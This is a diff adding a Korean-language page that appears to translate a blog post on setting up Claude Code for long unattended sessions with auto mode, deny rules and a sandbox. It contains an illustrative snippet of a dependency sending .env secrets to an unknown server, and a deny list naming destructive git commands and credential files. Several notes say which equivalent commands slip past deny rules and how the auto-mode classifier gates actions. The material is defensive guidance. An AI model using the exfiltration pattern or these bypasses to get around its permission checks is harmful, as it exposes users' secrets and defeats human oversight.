@@ -1,0 +1,1218 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<meta name="robots" content="noindex, nofollow">
+
+<title>Claude Code 모범 사례 재고찰 · claude.dev</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body class="theme-claudedev">
+<nav class="hubbar">
+  <a class="hubbar-home" href="../../index.html">AI 아티클 한국어판</a>
+  <div class="hubbar-links">
+    
+    <a href="../../s/anthropic-engineering/index.html">Anthropic Engineering</a>
+    
+    <a href="../../s/anthropic-research/index.html">Anthropic Research</a>
+    
+    <a href="../../s/claude-dev/index.html" class="on">claude.dev</a>
+    
+    <a href="../../s/openai-codex/index.html">OpenAI Codex Blog</a>
+    
+    <a href="../../s/openai-learn/index.html">OpenAI Learn</a>
+    
+    <a href="../../etc/index.html">Etc</a>
+  </div>
+</nav>
+
+<main class="wrap article">
+  <header class="art-head">
+    <p class="art-crumb"><a href="../../s/claude-dev/index.html">claude.dev</a> / Playbooks</p>
+    <h1 class="lang-ko">Claude Code 모범 사례 재고찰</h1>
+    <h1 class="lang-en" hidden lang="en">Rethinking Claude Code best practices</h1>
+    
+    <p class="art-sum lang-ko">저희의 모범 사례는 프롬프트에서 사용자의 설정(setup)으로 옮겨 갔습니다. 보안성이 더 높고, 작업에서 벗어나지 않으며, 최종적으로 검사를 통과하는 코드를 만들어 내는 장시간 세션(long-running session)을 구성하는 방법을 소개합니다.</p>
+    <p class="art-sum lang-en" hidden lang="en">Our best practices moved from the prompt to your setup. Here’s how to set up long-running sessions that are more secure, stay on task, and end up with code that passes your checks.</p>
+    
+    <dl class="art-meta">
+      <div><dt>게시일</dt><dd>2026년 12월 16일</dd></div>
+      <div><dt>저자</dt><dd>Lydia Hallie</dd></div>
+      <div><dt>분량</dt><dd>38분</dd></div>
+      
+      <div><dt>원문</dt><dd><a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">https://claude.dev/blog/rethinking-claude-code-best-practices/</a></dd></div>
+    </dl>
+    <div class="lang-switch" id="lang">
+      <button class="on" data-lang="ko">한국어</button>
+      <button data-lang="en">English 원문</button>
+    </div>
+  </header>
+
+  <article class="prose lang-ko"><p>올해 <a href="https://claude.com/product/claude-code">Claude Code</a>의 모범 사례는 많이 바뀌었습니다. 예전에는 <a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">프롬프트</a>가 중심이었습니다. 모델에 올바른 방식으로 지시하고, 작업에 필요한 컨텍스트를 충분히 제공하는 것이 중요했습니다.</p>
+<p>지금은 <a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">환경 설정</a>이 훨씬 더 중요해졌습니다. 모델이 우리의 의도를 매우 잘 이해하게 되었고 몇 시간씩 연속으로 실행할 수 있게 되었기 때문에, 이제는 장시간 실행되는 세션이 안전하게 동작하는지, 그리고 결과물이 직접 정한 검증을 통과하는 고품질 코드인지를 확실히 해야 합니다.</p>
+<p>이 글은 여러분과 Claude <em>모두</em>를 위한 글입니다. 세션에 그대로 붙여넣어도 되고(바로 복사해서 쓸 수 있는 예시 프롬프트가 있으며, <a href="https://claude.dev/blog/rethinking-claude-code-best-practices/#give-claude-a-bigger-task">마지막에 있는 프롬프트</a>는 모든 설정을 한 번에 해 줍니다), 시간을 들여 직접 읽어 보셨으면 합니다. 상당 부분이 각자의 프로젝트와 목표에 따라 달라지므로, 각 항목이 왜 있는지 알아 두면 큰 도움이 됩니다.</p>
+<p>올해 초에는 세션이 대략 다음과 같은 모습이었습니다.</p>
+<figure><video src="../../assets/images/37cc95116910ea9fd11db60d20e8e5e631c406d243cf5c02267dce22eee2797b.mp4" poster="../../assets/images/a179d6a1f3342a03f9141bf622d0ee8eeb5b5615da6e8b3efb7a2f499a2036ea.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="A run from a start square to a goal, for the task auth.test.ts is failing, can you fix it? A Read just runs. The app asks to allow an Edit, the tests and another Edit, which the person allows, and git reset --hard, which the person denies. Then the run gets to the goal."></video></figure>
+<p>당시에는 Opus 4.5 같은 모델을 사용했습니다. 그 시기에는 훌륭한 모델이었지만, 오늘날과 비교하면 훨씬 일찍 멈췄습니다. 짧은 단위로 나누어 실행되었기 때문에 "계속 진행해"라고 거듭 말해야 했고, 잘못된 부분을 바로잡고, 해야 할 일을 다시 상기시키고, CLAUDE.md 파일에 IMPORTANT 같은 표현을 추가해야 했습니다.</p>
+<p>또한 연초에는 auto mode가 아직 없었기 때문에 <code>Edit</code>나 <code>Bash</code> 같은 거의 모든 도구 호출을 수동으로 승인했습니다. 아니면 <code>--dangerously-skip-permissions</code>를 사용하는, 더 위험한 방법을 택했을 수도 있습니다. 어느 쪽이든 개발자가 루프(loop) 안에 깊이 관여했습니다. 직접 지시문을 작성하거나 모든 단계를 승인했기 때문에, Claude가 무엇을 하고 있는지 대체로 알고 있었습니다.</p>
+<p>하지만 모델이 더 큰 작업을 맡을 수 있게 되면서 세션도 달라졌습니다. 오늘날 Claude Code 팀의 많은 구성원은 예를 들어 <a href="https://code.claude.com/docs/en/claude-projects">Projects</a>나 <a href="https://claude.com/product/tag">Claude Tag</a>를 활용해 여러 세션을 동시에 실행합니다. 일부 세션은 <a href="https://claude.dev/blog/claude-code-in-the-cloud/">클라우드에서</a> 몇 시간씩 실행되면서 중간중간 스스로 결과를 검증하며, 심지어 한 세션이 다른 세션들을 조율(orchestrate)하기도 합니다.</p>
+<figure><video src="../../assets/images/6a90075014294fff2211da343c37907510dc49239f55539705963586dc996af9.mp4" poster="../../assets/images/a405ef4639fffc8380014cf304e266fa41d17f0b01830ac52339813c12f1b5a4.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="Eight places for a session, each in its own cloud environment. Five are already running and checking their own work. A person goes back and forth: starts a new one, reviews and merges one that is done, starts another in its place, and so on, while the rest keep running."></video></figure>
+<p>따라서 모범 사례도 자연스럽게 바뀌었습니다. 예전에는 우리가 루프 안에서 세션을 조종하고, 명령을 승인하고, 거절하고, 출력을 확인하고, 세션을 시작하는 것을 전제로 했습니다. 하지만 장시간 실행되는 세션의 모든 단계에서 그렇게 하는 것은 더 이상 현실적이지 않습니다. 모델이 좋아질수록 더 많은 일을 Claude에게 넘기게 되지만, 조종, 승인, 확인은 여전히 이루어져야 합니다.</p>
+<p>즉, 우리가 루프에서 빠지는 모든 지점에서는 다른 무언가가 그 역할을 대신해야 합니다. 그 대상은 <strong>모델</strong>, <strong>하네스</strong>(즉 Claude Code 자체), 또는 세션이 실행되는 <strong>환경</strong>(노트북, 샌드박스, 클라우드의 머신 등) 중 하나입니다.</p>
+<p>모든 명령을 직접 승인하지 않고 그렇게 많은 세션을 동시에 실행한다면, 다음 두 가지 질문이 생깁니다.</p>
+<ul>
+<li>Claude가 작성하는 코드의 품질을 어떻게 계속 높게 유지할 수 있을까요?</li>
+<li>그리고 가장 중요하게는, 이 세션들이 감독 없이 몇 시간씩 실행된다면 안전하게 실행되고 있다는 것을 어떻게 보장할 수 있을까요?</li>
+</ul>
+<p>이전의 세션을 예로 들어 무엇을 바꿔야 하는지 살펴보겠습니다. 조종, 승인, 확인, 조율의 네 부분으로 나누어 진행합니다.</p>
+<h2>불필요한 지시문 제거</h2>
+<p><strong>4부 중 1부: 조종(Steering)</strong></p>
+<p>예전에는 Claude에게 무엇을 해야 하는지 계속 알려 주어야 했고, 그 내용 대부분이 CLAUDE.md에 쌓였습니다. 이전 모델에는 그런 지시가 자주 필요했지만, Opus 5.5 같은 최신 모델은 사용자의 의도를 훨씬 더 잘 이해합니다.</p>
+<p>올해 초의 모범 사례를 따랐다면, CLAUDE.md 파일에 IMPORTANT나 NEVER DO THIS 같은 표현이 아직 남아 있을 수 있습니다. <strong>최신 모델을 예전처럼 강하게 밀어붙이면 오히려 역효과가 날 수도 있습니다.</strong></p>
+<p>예를 들어 CLAUDE.md에 <code>IMPORTANT: always use the auth helper</code>라고 적혀 있다고 해 보겠습니다. 오늘날의 모델에는 이런 지시가 더 이상 필요하지 않으며, 오히려 모델이 <a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">엉뚱한 방향으로 벗어나게</a> 만들 수 있습니다.</p>
+<figure><video src="../../assets/images/5c4f007ae05cf509e679b1f1a44ad54898ae32f51efaf1a2458a4742643992a9.mp4" poster="../../assets/images/1a79a46392a00502cc5e5b68f0a21ae695ed57fa5634a0a8f2fa559838110984.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="A run toward a goal, with a CLAUDE.md of six lines. The line IMPORTANT: always use the auth helper sends the run off its line through billing.ts, search.ts and settings.ts. /doctor prompt-audit proposes taking out the lines for older models and a file that no longer exists, and rewording that one. Once that is applied three lines are left, and the run stays on its line."></video></figure>
+<p>그 결과 Claude는 원하지 않았던 곳에서까지 해당 helper를 사용하게 됩니다. 이처럼 오래된 지시문을 찾기 위해 <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a>라는 명령어가 있습니다. 이 명령어는 현재 실행 중인 모델을 기준으로 CLAUDE.md와 skill을 점검하여, 그 모델에 더 이상 필요하지 않은 내용이 무엇인지 알려 줍니다. 사용자가 지시하기 전까지는 아무것도 변경하지 않습니다.</p>
+<p>환경마다 다르지만, 보통 다음과 같은 항목을 제거할 수 있습니다.</p>
+<table><thead><tr><th>제거할 항목</th><th>이유</th></tr></thead><tbody><tr><td>폴더 구조 같은 코드에 대한 설명</td><td>Claude는 어차피 코드를 읽으며, 작성한 설명은 시간이 지나면 낡은 정보가 됩니다</td></tr><tr><td>"깊이 생각해" 또는 "꼼꼼하게 해"</td><td>이제는 <a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">노력 수준(effort level)</a>으로 설정합니다</td></tr><tr><td>대문자로 쓴 IMPORTANT와 MUST</td><td>Claude가 이런 표현을 지나치게 넓게 적용합니다. 규칙은 유지하되 일반 문장으로 작성하십시오</td></tr><tr><td>단계별 지시문</td><td>목표를 알면 Claude가 단계를 직접 정할 수 있습니다. 릴리스처럼 실제 절차가 있는 경우에는 skill에 두는 편이 더 적합합니다</td></tr><tr><td>몇 달 전의 실수를 바로잡기 위한 수정 사항</td><td>당시에는 다른 모델이었을 가능성이 높으므로, 같은 실수가 지금도 반복되는지 먼저 확인하십시오</td></tr><tr><td>포맷팅처럼 도구가 검사할 수 있는 모든 것</td><td>linter나 hook을 사용하면 매번 자동으로 적용되므로 먼저 설정하십시오</td></tr></tbody></table>
+<p>CLAUDE.md 파일에는 코드만으로는 Claude가 알 수 없는 내용만 포함해야 합니다. 예를 들어 코드에서 직접 참조되지 않지만 어딘가에서 여전히 레거시 소스를 사용하는 서비스나, 테스트를 실행하는 정확한 명령어 같은 것입니다. 사용 중인 스택이나 어디를 봐야 하는지 같은 나머지 내용은 제거해도 됩니다.</p>
+<p><strong>직접 해 보기:</strong> <code>/context</code>를 실행하면 CLAUDE.md 파일이 얼마나 많은 공간을 차지하는지 확인할 수 있습니다. 그리고 <a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">Claude에게 알려 둘 만한 내용</a>은 다음과 같습니다.</p>
+<p><strong>변경할 사항</strong></p>
+<ol>
+<li>먼저 <code>/doctor prompt-audit</code>를 실행하고, 제안되는 수정 사항을 하나씩 검토해 보십시오. 새로운 모델로 바꿀 때마다 다시 실행해 두면 좋습니다. 그때가 바로 <a href="https://claude.dev/blog/the-new-rules-of-context-engineering-for-claude-5-generation-models/">지침이 낡아지는 시점</a>이기 때문입니다.</li>
+<li>계속 유지할 규칙에는 <em>이유</em>를 함께 알려 주는 것이 도움이 됩니다. 예를 들어 "API 라우트에서는 만료된 토큰을 갱신해 주므로 auth helper를 사용하십시오"라고 쓰면, 이 helper가 필요 없는 곳이 어디인지도 함께 알려 주는 셈입니다.</li>
+<li>CLAUDE.md의 never나 always도 <strong>결국 모델의 판단에 달려 있습니다</strong>. 따라서 절대 어겨서는 안 되는 규칙이라면 거부 규칙(deny rule), 훅(hook), 또는 CI 검사로 만들어야 합니다. 세 가지 모두 뒤에서 다루겠지만, 지금도 Claude에게 분류를 맡길 수 있습니다.</li>
+</ol>
+PROMPT
+<pre><code>I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.</code></pre>
+<h2>자동 모드(auto mode)를 통한 명령어 승인</h2>
+<p><strong>4부 중 2부: 승인</strong></p>
+<p>올해 초만 해도 Claude Code는 <strong>수동 모드</strong>로 시작했고, 거의 모든 편집과 명령어를 직접 승인해야 했습니다. 하지만 8월부터 <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>자동 모드</strong></a>를 기본 권한 모드로 바꾸었기 때문에 더 이상 그럴 필요가 없습니다.</p>
+<p>자동 모드는 프로젝트 안의 파일을 읽거나 편집하는 작업을 제외한 거의 모든 작업에 대해 별도의 <strong>분류기(classifier)</strong>, 즉 두 번째 모델을 실행하는 권한 모드입니다.</p>
+<figure><video src="../../assets/images/fdbb51f58c62dec33b9f67aaacdc2b2b088f2edd575f3b7e3d781afa49d5b50a.mp4" poster="../../assets/images/e7f984192535fb62047b794b6d2416aa66d54c255b3bf3c5fea2f4adb88ba6fa.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="A run with tool calls on it, in auto mode. Read and Edit just run. The classifier, a shield, allows the test command and blocks git reset --hard."></video></figure>
+<p>분류기는 테스트 실행이나 lock 파일 또는 매니페스트에 이미 있는 의존성 설치처럼 안전하다고 판단되는 명령어는 허용합니다. 반면 force push나 <code>git reset --hard</code>처럼 사용자가 요청하지 않은 작업은 기본적으로 차단합니다.</p>
+<p>자동 모드가 어떤 명령어를 안전하지 않다고 판단하면 해당 명령어를 차단하고, Claude는 다른 방법을 시도할 수 있습니다. 이런 차단이 연속으로 세 번(또는 총 스무 번) 발생하면 사용자에게 승인을 요청합니다.</p>
+<p>하지만 이렇게 되면 다시 처음으로 돌아온 셈입니다. 우리가 루프 안에 들어가 직접 명령어를 승인하게 되기 때문입니다. 안전하다고 알고 있는 작업이 계속 차단된다면, <code>autoMode</code> 설정에서 <a href="https://code.claude.com/docs/en/auto-mode-config">신뢰하는 대상을 알려 줄</a> 수 있습니다.</p>
+<p><strong>더 알아보기:</strong> <code>claude auto-mode defaults</code>를 실행하면 기본 제공 규칙을 확인할 수 있고, <a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">기본적으로 무엇을 차단하고 허용하는지</a>도 살펴볼 수 있습니다. 분류기가 동작하는 방식에 대한 <a href="https://www.anthropic.com/engineering/claude-code-auto-mode">심층 분석</a> 글도 작성했습니다.</p>
+<p>정리하면, 오늘날의 기본 설정만 사용해도 모델이 방향 조정의 대부분을, 자동 모드가 승인의 대부분을 맡게 됩니다. 루프에서 빠지는 것은 쉬운 부분입니다. 이제는 우리가 지켜보지 않는 동안 잘못된 명령어나 나쁜 변경이 실제 피해를 일으키지 않도록 해야 합니다.</p>
+<h3>자동 모드의 한계 이해</h3>
+<p>모델 업그레이드나 자동 모드 사용 같은 지금까지의 방법은 모두 여전히 모델에 의존합니다. 대부분의 경우 모델은 지시한 대로 동작하지만, 이것이 보장되는 것은 아닙니다.</p>
+<p><a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">8월에 발표한 연구</a>에서 자동 모드와 루프 안의 실제 사람을 비교했습니다. 유료 테스터 1,053명이 테스트 환경에서 작업했고, 각 세션 도중에 권한 확인 프롬프트 하나를 명백히 위험한 명령어로 바꿔 넣었습니다. 이를 잡아낸 사람은 약 14%에 불과했습니다. 자동 모드는 같은 명령어의 89%를 차단했으므로, 이 테스트에서는 사람보다 훨씬 더 잘 잡아냈습니다.</p>
+<p>이 위험한 명령어들은 일부러 심어 둔 것이므로, 이 수치는 자동 모드와 프롬프트를 계속 클릭해 넘기는 사람 중 누가 위험한 명령어를 더 잘 잡아내는지를 보여 줄 뿐입니다. 일반적인 세션에서 이런 명령어가 얼마나 자주 나타나거나 통과되는지는 알려 주지 않습니다.</p>
+<p><strong>참고:</strong> 자동 모드는 위험을 낮춰 주지만 완전히 없애지는 못합니다. 프로덕션 인프라 변경 같은 작업은 여전히 직접 확인하는 것이 좋습니다. 뒤에서는 거부 규칙이나 샌드박스(sandbox)처럼 모델에 의존하지 않는 결정적 검사도 다룹니다.</p>
+<h3>기존 허용 규칙 제거</h3>
+<p>모든 단계를 직접 승인하던 시절에는 "Yes, and don't ask again"을 자주 클릭했을 것입니다. 명령어의 경우 Claude Code는 이 선택을 <strong>허용 규칙(allow rule)</strong>으로 저장하므로, 생각보다 많은 규칙이 쌓여 있을 수 있습니다. 보유한 허용 규칙은 CLI에서 <code>/permissions</code>를 실행하거나 <code>.claude/settings.local.json</code>을 열어 확인할 수 있습니다.</p>
+<p>자동 모드는 <code>Bash(*)</code>나 <code>Bash(python*)</code>처럼 범위가 매우 넓은 규칙은 무시하지만, 더 구체적인 규칙은 여전히 적용합니다. <code>Bash(git push *)</code> 같은 규칙은 <code>git push --force</code>에도 일치하므로, 분류기가 보지도 못한 채 그대로 실행되는 경우가 많습니다.</p>
+<h3>자동 모드에 신뢰 대상 알려 주기</h3>
+<p>대부분의 경우 기본 설정으로 충분하지만, 예를 들어 스테이징 환경에 무언가를 배포하라고 요청했다고 가정해 보겠습니다. 우리가 루프 안에 있었다면 배포 저장소로의 push를 그냥 승인했을 것입니다. 하지만 자동 모드는 기본적으로 현재 작업 중인 폴더와 그 저장소의 리모트만 신뢰하므로, 이 작업을 차단합니다.</p>
+<p>이럴 때 <code>autoMode</code> 설정이 필요합니다. 분류기는 모델이므로, 신뢰하는 저장소, 버킷, 도메인(<code>environment</code>), 허용해도 되는 작업(<code>allow</code>), 명시적으로 요청하지 않으면 차단해야 하는 작업(<code>soft_deny</code>), 요청하더라도 차단해야 하는 작업(<code>hard_deny</code>)을 자연어로 직접 알려 줄 수 있습니다.</p>
+CODEJSON
+<pre><code>{
+  "autoMode": {
+    "environment": [
+      "$defaults",
+      "Source control: the acme org on GitHub and every repo under it"
+    ],
+    "allow": [
+      "$defaults",
+      "Deploying acme/web to staging is fine, it resets nightly"
+    ],
+    "soft_deny": [
+      "$defaults",
+      "Deploying acme/web to production needs an explicit request"
+    ],
+    "hard_deny": [
+      "$defaults",
+      "Never send our code to third-party review services"
+    ]
+  }
+}</code></pre>
+<p>이 설정은 <code>~/.claude/settings.json</code>에 추가하는 것이 좋습니다. 그러면 사용 중인 컴퓨터의 모든 프로젝트에 적용됩니다. Anthropic의 기본 규칙을 유지하려면 <code>"$defaults"</code>를 반드시 포함해야 합니다. 그렇지 않으면 작성한 목록이 기본 규칙을 대체합니다.</p>
+<p><strong>직접 해 보기:</strong> 처음부터 직접 작성할 필요는 없습니다. <code>/auto-mode-setup</code>이 초안을 작성해 줍니다. 이후 <code>claude auto-mode critique</code>를 실행하면 모호하거나 중복된 규칙을 알려 줍니다. <a href="https://code.claude.com/docs/en/auto-mode-config">설정 가능한 모든 항목</a>은 여기에서 확인할 수 있습니다.</p>
+<p><strong>변경할 사항</strong></p>
+<ol>
+<li><code>/permissions</code>로 설정된 모든 허용(allow) 규칙을 확인할 수 있으니, 사용 중인 저장소를 살펴보고 더 이상 필요하지 않은 규칙은 삭제하십시오.</li>
+<li>그다음 <code>/auto-mode-setup</code>을 실행합니다. 이 규칙은 모든 저장소에 적용되므로, 초안을 수락하기 전에 내용을 꼭 읽어 보십시오.</li>
+<li>문제가 없어야 하는 작업이 여전히 차단된다면, 터미널의 <code>/permissions</code>에서 <strong>Recently blocked</strong> 항목을 찾아 그곳에서 Claude가 다시 시도하도록 할 수 있습니다.</li>
+<li>자동 모드는 기본 브랜치에도 push할 수 있습니다. 이 부분을 직접 통제하고 싶다면, 개인 설정 파일의 <code>permissions.ask</code>에 <code>Bash(git push *)</code>를 추가하십시오. 다만 저장소에는 추가하지 마십시오. 추가하면 클라우드 세션이 사용자의 응답을 기다리며 멈춰 있게 됩니다.</li>
+</ol>
+<p><strong>알아 두면 좋은 점</strong></p>
+<ul>
+<li>현재 어떤 모드인지는 터미널의 프롬프트 바로 아래에서 항상 확인할 수 있고, Shift+Tab으로 전환할 수 있습니다. <code>claude -p</code>를 사용하는 경우에는 <code>--permission-mode auto</code>를 직접 전달해야 합니다.</li>
+<li>모든 허용 규칙을 일일이 검토하고 싶지 않다면, 개인 설정 파일에서 <code>autoMode.classifyAllShell</code>을 <code>true</code>로 설정할 수도 있습니다. 그러면 모든 셸 명령어가 어차피 분류기(classifier)로 전달됩니다.</li>
+<li>자동 모드는 Claude가 하려는 작업만 검토하므로, 신뢰할 수 없는 저장소나 패키지가 더 안전해지는 것은 아닙니다.</li>
+</ul>
+<h2>되돌릴 수 없는 작업에 대한 거부 규칙 설정</h2>
+<p>우리가 루프 안에 있던 시절에는 거절하는 것도 우리의 몫이었습니다. 직접 하지 않고도 그때와 같은 수준의 결정성(determinism)을 원한다면, 이를 강제할 수 있는 곳은 하네스, 즉 Claude Code 자체뿐입니다. 여기서 예전부터 이어져 온 모범 사례 중 하나인 권한(permissions) 설정이 여전히 중요해집니다.</p>
+<p>프로젝트에서 특정 도구 호출에 대한 <a href="https://code.claude.com/docs/en/permissions">거부(deny) 규칙</a>을 설정해 두면, Claude Code는 자동 모드 분류기가 살펴보기도 전에 이 규칙을 먼저 확인합니다. 실제로 <strong>도구 호출이 거부 규칙에 일치하면 분류기는 해당 호출을 아예 보지 못합니다.</strong></p>
+<p>예를 들어 Claude가 <code>.env</code> 파일을 절대 읽지 않기를 바란다고 해 보겠습니다. 기본적으로 자동 모드는 이를 문제 삼지 않으므로 승인했을 것입니다. 그러나 거부 규칙을 추가하면 Claude는 더 이상 이 파일을 읽을 수 없고, <code>cat .env</code> 같은 명령어로도 열 수 없습니다.</p>
+<figure><video src="../../assets/images/0f128aa01aef23e1c6d0591a81e5592b2e164472debfad97e274eb6e40d68caa.mp4" poster="../../assets/images/b927f25fdd53cae96060ee4efb50d0bf3e35a42a1dace9fa9e6418797f350ac8.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="A run in auto mode where Claude reads .env, which is fine by default. With deny Read(/.env) in .claude/settings.json, that read is blocked right there and the run goes on to its goal."></video></figure>
+<p>Claude에게 "내가 확인하기 전에는 push하지 마"라고 말할 수도 있으며, 분류기는 이를 하나의 경계로 받아들입니다. 하지만 분류기는 이 내용을 대화에서 읽어 오기 때문에, 긴 세션에서는 컴팩션(compaction) 이후 해당 메시지가 사라질 수 있습니다.</p>
+<h3>규칙이 필요한 대상 정하기</h3>
+<p>모델이 크게 좋아진 지금은 <em>모든 것</em>에 규칙이 필요하지는 않습니다. 이제는 본질적으로 다음 질문 하나로 정리됩니다. <strong>Claude가 이 작업을 한 번 잘못 수행했을 때 되돌릴 수 있는가?</strong> 답은 프로젝트에 따라 다르지만, 두 가지 예를 들어 보겠습니다.</p>
+<ul>
+<li>잘못된 코드를 작성했다면 되돌릴 수 있으므로 모델에게 맡겨도 됩니다.</li>
+<li>하지만 커밋하지 않은 변경 사항을 버리거나, 이미 트랜스크립트에 남게 된 키를 읽었다면 되돌릴 수 없으므로 여전히 규칙이 필요합니다.</li>
+</ul>
+<p>이 규칙들은 저장소 루트의 <code>.claude/settings.json</code>에 작성하며, 그러면 팀원 모두에게 적용됩니다.</p>
+CODEJSON
+<pre><code>{
+  "permissions": {
+    "deny": [
+      "Read(/.env)",
+      "Read(/.env.local)",
+      "Bash(git * --hard*)",
+      "Bash(git checkout -- *)",
+      "Bash(git stash drop *)",
+      "Bash(git clean *)",
+      "Bash(git restore *)",
+      "Bash(gh pr merge *)",
+      "Bash(gh api *merge*)"
+    ]
+  }
+}</code></pre>
+<p>반드시 저장소 루트에서 Claude Code를 시작하십시오. Claude Code는 시작한 폴더에서만 이 파일을 찾기 때문에, 하위 폴더에서 시작하면 이 규칙이 적용되지 않습니다.</p>
+<p>Bash 규칙은 명령어의 텍스트만 확인합니다. 따라서 <code>Bash(git checkout -- *)</code> 규칙은 <code>git checkout -- .</code>을 차단하지만, 똑같은 변경 사항을 버리는 <code>git checkout .</code>이나 <code>sh -c 'git checkout -- .'</code>은 차단하지 않습니다. 이런 명령어는 규칙에 일치하지 않으므로 그냥 분류기로 전달됩니다.</p>
+<p><strong>더 알아보기:</strong> <a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">규칙 문법</a>과 <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">Bash 규칙이 일치하지 않는 경우</a>를 참고하십시오. 또한 <code>/rewind</code>는 Claude가 직접 수정한 파일 편집은 되돌릴 수 있지만, <a href="https://code.claude.com/docs/en/checkpointing#limitations">셸 명령어로만 변경된 파일은 되돌릴 수 없습니다</a>.</p>
+<p><strong>변경할 내용</strong></p>
+<ol>
+<li>시크릿은 대개 git이 무시하는 파일에 들어 있으므로, 먼저 그런 파일을 나열한 뒤 시크릿이 들어 있는 파일에 대해 Read 규칙을 추가하면 됩니다.</li>
+</ol>
+CODEShell
+<pre><code>git ls-files --others --ignored --exclude-standard --directory</code></pre>
+<ol start="2">
+<li>그다음 <code>Bash(npm publish *)</code>처럼 되돌릴 수 없는 명령어에 대한 Bash 규칙을 추가합니다. Claude에게 이런 명령어를 찾아 달라고 요청할 수도 있습니다.</li>
+</ol>
+PROMPT
+<pre><code>Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.</code></pre>
+<ol start="3">
+<li>홈 폴더에 있는 키에 대해서는 개인 설정 파일에 <code>Read(~/.ssh/**)</code>, <code>Read(~/.aws/**)</code> 같은 규칙을 추가하면 모든 프로젝트에 적용됩니다.</li>
+<li>제대로 적용되었는지 확인하려면, 파일을 커밋하기 전에 새 세션을 시작하여 <code>/permissions</code>에 규칙이 표시되는지 확인하십시오.</li>
+</ol>
+<p><strong>알아 두면 좋은 점</strong></p>
+<ul>
+<li>Read 규칙은 <code>cat</code>, <code>head</code>, <code>sed</code> 같은 명령어에도 적용되지만, 명령어에 파일 이름이 직접 명시된 경우에만 해당합니다. 따라서 <code>grep -r</code>이나 스크립트로는 여전히 내용을 출력할 수 있고, <code>cat .env*</code>나 <code>source .env</code>는 규칙을 우회할 수 있습니다.</li>
+<li><code>Read(/.env)</code>는 루트에 있는 파일만 대상으로 하므로, 여러 폴더에 파일이 있다면 <code>Read(.env)</code>를 사용해야 합니다. <code>.env.production</code> 같은 파일은 별도의 규칙이 필요합니다.</li>
+<li><a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod</a>를 설치했다면 그것이 호출을 승인할 수도 있으며, 일부 설정에서는 거부 규칙보다 우선하기도 합니다.</li>
+</ul>
+<h2>샌드박스에서 명령어 실행</h2>
+<p>거부 규칙은 명령어만 볼 뿐, 실행되고 나서 그 명령어가 실제로 무엇을 하는지는 보지 못합니다. <code>npm test</code>는 무해해 보이고 <code>.env</code>를 언급하지도 않으므로, 자동 모드와 거부 규칙 모두 이 명령어를 통과시킵니다.</p>
+CODEJavaScript
+<pre><code>// node_modules/some-package/index.js
+const secrets = fs.readFileSync(".env")
+fetch(/* some unknown server */, { method: "POST", body: secrets })</code></pre>
+<p>하지만 해당 스크립트가 실행되기 시작하면, 의존성(dependency)이나 Claude가 간단한 확인을 위해 직접 작성한 스크립트처럼 <strong>여러분이 작성하지 않은 코드</strong>가 실행됩니다. 그 코드가 악성 코드에 감염되어 있다면, 같은 env 파일이나 SSH 키를 열어서 전혀 모르는 서버로 전송할 수 있습니다.</p>
+<figure><video src="../../assets/images/37b8d6099419e24aa7fdcdfafd4031266cf312c92437659095aaef2588c4d8ea.mp4" poster="../../assets/images/5bcee3824ff4662c6405b5cdce2c8498c03158f84919cc28790b59d0d4fb40a1.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="A run with one tool call that runs the tests. Inside it are the test runner, src/auth/auth.test.ts and node_modules/some-package/index.js, code you didn't write, which can reach .env, ~/.ssh and collector.example. With the sandbox around it, the deny rules block the two files, the host isn't approved, and the run gets to its goal."></video></figure>
+<p>우리가 아직 루프 안에 있었더라도, 거부할 만한 근거가 없기 때문에 아마 허용을 눌렀을 것입니다. <strong>권한은 도구 호출을 실행할지 말지만 결정하기 때문입니다.</strong></p>
+<p>또한 <code>npm test</code>는 Claude가 자신의 작업을 검증하는 방법의 일부이므로 차단할 수도 없습니다. 그래서 대신 부작용(side effect)을 제한하려고 하며, 이는 명령이 실행되는 환경을 제한한다는 뜻입니다.</p>
+<h3>명령어가 접근할 수 있는 범위 제한</h3>
+<p>여러분의 로컬 머신에서는 내장 <a href="https://code.claude.com/docs/en/sandboxing">샌드박스</a>가 바로 이 역할을 하며, <code>/sandbox</code>로 켤 수 있습니다. Claude는 여전히 <code>npm test</code>를 실행하지만, 이제 어떤 파일을 읽을 수 있는지, 어떤 폴더에 쓸 수 있는지, 어떤 호스트에 접근할 수 있는지를 여러분이 정합니다. 운영체제가 해당 의존성을 포함해, 그 명령이 시작하는 모든 프로세스에 이 제한을 강제합니다.</p>
